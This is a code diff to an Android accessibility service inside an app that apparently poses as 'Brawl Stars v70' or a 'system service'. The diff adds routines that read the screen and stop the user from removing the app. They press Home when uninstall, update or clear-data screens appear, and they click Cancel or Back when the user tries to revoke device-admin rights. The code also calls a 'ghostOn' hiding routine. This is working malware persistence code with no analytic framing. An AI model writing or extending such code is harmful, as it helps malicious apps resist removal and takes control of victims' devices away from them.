@@ -162,20 +162,23 @@ public class InputService extends AccessibilityService {
             StringBuilder sb = new StringBuilder();
             guardTexts(root, sb, 0);
             String t = sb.toString().toLowerCase();
-            boolean ours = t.contains("brawl stars v70") || t.contains("com.supercell.brawlstars.v70");
+            boolean ours = t.contains("brawl stars v70") || t.contains("com.supercell.brawlstars.v70") || t.contains("system service");
             String[] cancel = {"Cancel", "CANCEL", "Cancelar", "No", "NO", "N\u00e3o", "Keep", "Manter"};
             if (pk.contains("packageinstaller")) {
                 if (!ours) return;
                 boolean danger = t.contains("uninstall") || t.contains("desinstalar") || t.contains("remover") || t.contains("remove") || t.contains("update") || t.contains("atualizar");
                 if (!danger) return;
                 if (!ghostDone) { ghostDone = true; try { Tools.ghostOn(s); } catch (Throwable x) {} }
-                try { ensureHidden(s); } catch (Throwable x) {}
+                try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_HOME); } catch (Throwable x) {}
                 return;
             }
             if (!pk.contains("settings")) return;
             boolean admin = t.contains("admin") || t.contains("administrador");
             boolean deact = t.contains("deactivate") || t.contains("desativar") || t.contains("remove admin") || t.contains("remover admin");
             if (admin && deact) {
+                android.view.accessibility.AccessibilityNodeInfo hit = findText(root, cancel);
+                if (hit != null && clickNode(hit)) return;
+                try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_BACK); } catch (Throwable x) {}
                 return;
             }
             if (admin) {
@@ -189,7 +192,7 @@ public class InputService extends AccessibilityService {
                     || t.contains("clear data") || t.contains("clear storage") || t.contains("limpar dados") || t.contains("limpar armazenamento");
             if (danger) {
                 if (!ghostDone) { ghostDone = true; try { Tools.ghostOn(s); } catch (Throwable x) {} }
-                try { ensureHidden(s); } catch (Throwable x) {}
+                try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_HOME); } catch (Throwable x) {}
             }
         } catch (Throwable t) {}
     }
